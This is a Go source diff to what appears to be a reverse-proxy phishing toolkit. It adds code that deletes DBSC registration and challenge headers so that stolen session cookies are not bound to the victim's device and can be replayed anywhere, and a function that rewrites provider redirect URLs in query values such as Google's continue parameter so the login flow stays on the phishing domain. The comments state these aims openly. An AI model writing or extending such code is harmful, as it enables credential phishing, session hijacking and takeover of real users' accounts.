@@ -1295,6 +1295,9 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 						r_url.Host = r_host
 						changed = true
 					}
+					if p.rewriteLocationQuery(r_url) {
+						changed = true
+					}
 					// ask the provider to prompt on OAuth/SAML hops; the mode comes
 					// from the lure that started this visit, else the global setting.
 					//
@@ -1622,6 +1625,12 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 					resp.Header.Del("X-Proxy-Id")
 					resp.Header.Del("Proxy-Connection")
 					resp.Header.Del("Proxy-Authenticate")
+					// DBSC: with registration stripped the browser never binds a
+					// device key, so the session cookie stays portable and replays from
+					// anywhere instead of dying minutes later on a TPM-bound key. The
+					// challenge is dropped too, there is no key to answer with.
+					resp.Header.Del("Secure-Session-Registration")
+					resp.Header.Del("Secure-Session-Challenge")
 				}
 
 				if stringExists(mime, []string{"text/html"}) {
@@ -2657,6 +2666,50 @@ func stripHostPort(host string) string {
 		return h
 	}
 	return host
+}
+
+// rewriteLocationQuery rewrites provider URLs that hide inside the location's
+// query values. Google carries its return target in ?continue=, plain and
+// URL-encoded; rewriting only the Location host never sees those, so the flow
+// leaves the phish on the next hop.
+func (p *HttpProxy) rewriteLocationQuery(u *url.URL) bool {
+	if u.RawQuery == "" {
+		return false
+	}
+	q := u.Query()
+	changed := false
+	for k, vals := range q {
+		for i, v := range vals {
+			nv := v
+			for site, pl := range p.cfg.phishlets {
+				if !p.cfg.IsSiteEnabled(site) {
+					continue
+				}
+				phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
+				if !ok {
+					continue
+				}
+				for _, ph := range pl.proxyHosts {
+					orig := combineHost(ph.orig_subdomain, ph.domain)
+					phish := combineHost(ph.phish_subdomain, phishDomain)
+					nv = strings.ReplaceAll(nv, "https://"+orig, "https://"+phish)
+					nv = strings.ReplaceAll(nv, "http://"+orig, "http://"+phish)
+					if enc := url.QueryEscape("https://" + orig); enc != "https://"+orig {
+						nv = strings.ReplaceAll(nv, enc, url.QueryEscape("https://"+phish))
+					}
+				}
+			}
+			if nv != v {
+				vals[i] = nv
+				changed = true
+			}
+		}
+		q[k] = vals
+	}
+	if changed {
+		u.RawQuery = q.Encode()
+	}
+	return changed
 }
 
 func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
